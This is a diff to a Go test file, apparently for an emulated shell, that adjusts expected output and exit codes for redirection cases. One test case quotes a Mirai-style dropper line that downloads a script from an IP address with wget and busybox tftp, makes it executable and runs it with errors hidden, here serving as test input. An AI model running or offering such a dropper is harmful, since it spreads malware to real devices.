@@ -122,9 +122,9 @@ func TestRedirects(t *testing.T) {
 		{"cat /nofile 2>&1 >/dev/null", noFile, 1},
 		{"cd /tmp; cat /nofile >f 2>&1; cat f", noFile, 0},
 		{"cd /tmp; cat /nofile 2>err; cat err", noFile, 0},
-		{"cat /nofile &>/dev/null", "", 1}, // bash's "&>" (ash has it with ASH_BASH_COMPAT)
-		{"cat /nofile >&/dev/null", "", 1}, // ">&file" = "&>file"
-		{"cat /nofile 2>&/dev/null", "-sh: redir error\n", 1},
+		{"cat /nofile &>/dev/null", "", 1},                    // bash's "&>" (ash has it with ASH_BASH_COMPAT)
+		{"cat /nofile >&/dev/null", "", 1},                    // ">&file" = "&>file"
+		{"cat /nofile 2>&/dev/null", "-sh: redir error\n", 2}, // an error that ends the line: $? = 2
 		{"nosuchcmd 2>/dev/null", "", 127},
 		{"echo hi > /missing/x 2>/dev/null", "-sh: can't create /missing/x: nonexistent directory\n", 1},
 		{"echo hi 2>/dev/null > /missing/x", "", 1}, // 2 already pointed to /dev/null
@@ -149,9 +149,11 @@ func TestRedirects(t *testing.T) {
 		{"echo a > | grep a", "-sh: syntax error: unexpected \"|\"\n", 2},
 		{"cd /tmp; echo a >|f; cat f", "a\n", 0}, // ">|" (no space) is ash's "clobber": a plain ">" here
 
-		// a Mirai-style dropper line: every error hidden (nothing was downloaded, so sh can't open x.sh: 2)
+		// a Mirai-style dropper line: nothing was downloaded (tftp's timeout unlinks the file it made), so
+		// chmod's error shows (the only one not hidden) and sh can't open x.sh: 2
 		{"cd /tmp || cd /var/run; wget http://203.0.113.5/x.sh -O- >/dev/null 2>&1; " +
-			"busybox tftp -g -r x.sh 203.0.113.5 >/dev/null 2>&1; chmod 777 x.sh; sh x.sh >/dev/null 2>&1", "", 2},
+			"busybox tftp -g -r x.sh 203.0.113.5 >/dev/null 2>&1; chmod 777 x.sh; sh x.sh >/dev/null 2>&1",
+			"chmod: x.sh: No such file or directory\n", 2},
 	}
 	for _, tt := range tests {
 		if got, code, _ := noColors().Run(tt.line); got != tt.want || code != tt.code {
